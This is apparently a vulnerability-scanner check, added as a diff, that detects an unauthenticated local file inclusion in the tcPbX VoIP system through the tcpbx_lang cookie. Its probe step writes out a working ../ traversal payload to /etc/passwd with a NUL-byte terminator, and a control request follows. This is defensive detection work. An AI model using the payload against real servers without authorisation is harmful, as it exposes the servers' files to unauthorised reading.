@@ -1,0 +1,107 @@
+# tcPbX < 1.2.1 — local file inclusion through the tcpbx_lang cookie
+#
+# tcPbX (VoIP phone system, tcpbx.org) before 1.2.1 builds the language file path of /tcpbx/ from the
+# tcpbx_lang cookie without sanitising it, so "../" sequences and a trailing NUL byte (%00) make the
+# page include any local file.
+#
+# Detection (QoD 75):
+#   1. GET /tcpbx/ with the cookie tcpbx_lang=<10 x ../>/etc/passwd%00 returns a page that is tcPbX
+#      (">www.tcpbx.org" and "<title>tcPbX</title>") and carries a passwd root line.
+#   2. Control: the same request with a file that cannot exist must NOT carry the signature, so
+#      servers that return the same content for every cookie are discarded.
+# Read-only: only a world-readable system file is requested.
+#
+# No CVE is assigned; CVSS is left unset.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_tcpbx_voip_lfi_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: it needs the tcPbX CPE detected first; this feed gates on the page
+# markers directly, and adds a control request for an absent file.
+uid: 059ba711-abaf-49b2-9e66-ba9090ed70d5
+name: "tcPbX tcpbx_lang cookie local file inclusion"
+description: |
+  tcPbX versions before 1.2.1 include a local file whose name is taken from the tcpbx_lang cookie, so a
+  remote attacker can read arbitrary files of the server without authentication.
+
+  This check requests /tcpbx/ with the cookie tcpbx_lang set to a ../ traversal to /etc/passwd followed
+  by %00 and reports the vulnerability when the reply is 200, is the tcPbX page and carries a passwd
+  root line. A second request for a file name that cannot exist must
+  carry no such line; a server that returns the same content for every file name is not reported.
+  Only a world-readable system file is requested.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [tcpbx, voip, file-read, lfi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2016/gb_tcpbx_voip_lfi_vuln.nasl (GPL-2.0-only)
+  - "https://www.exploit-db.com/exploits/40013"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ tok: "nc" + rand_hex(5) }
+    store_as: q
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: null}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: null}
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/tcpbx/"
+    headers:
+      Cookie: "tcpbx_lang=../../../../../../../../../../etc/passwd%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: probe
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/tcpbx/"
+    headers:
+      Cookie: "tcpbx_lang=../../../../../../../../../../etc/noctis-absent-{{q.tok}}%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'probe.status == 200 && type_of(probe.body) == "string" && ereg("root:[^:\r\n]*:0:[01]:", probe.body)'
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(probe.body) == "string" { probe.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let product = stridx(p, ">www.tcpbx.org") >= 0 && stridx(p, "<title>tcPbX</title>") >= 0;
+      #{ ok: probe.status == 200 && ctl.status > 0 && product && ereg("root:[^:\\r\\n]*:0:[01]:", p)
+            && !ereg("root:[^:\\r\\n]*:0:[01]:", c) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "tcPbX tcpbx_lang cookie local file inclusion"
+        description: "/tcpbx/ with a tcpbx_lang cookie traversing to /etc/passwd returned the tcPbX page with the content of the passwd file, while the same request for a file that cannot exist returned none: the application includes whatever file the cookie names, so any local file can be read without authentication."
+        remediation: "Upgrade tcPbX to 1.2.1 or later."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "/tcpbx/ with cookie tcpbx_lang=../../..//etc/passwd%00 returned the tcPbX page with a passwd root line; the request for an absent file did not"
+      stop: true
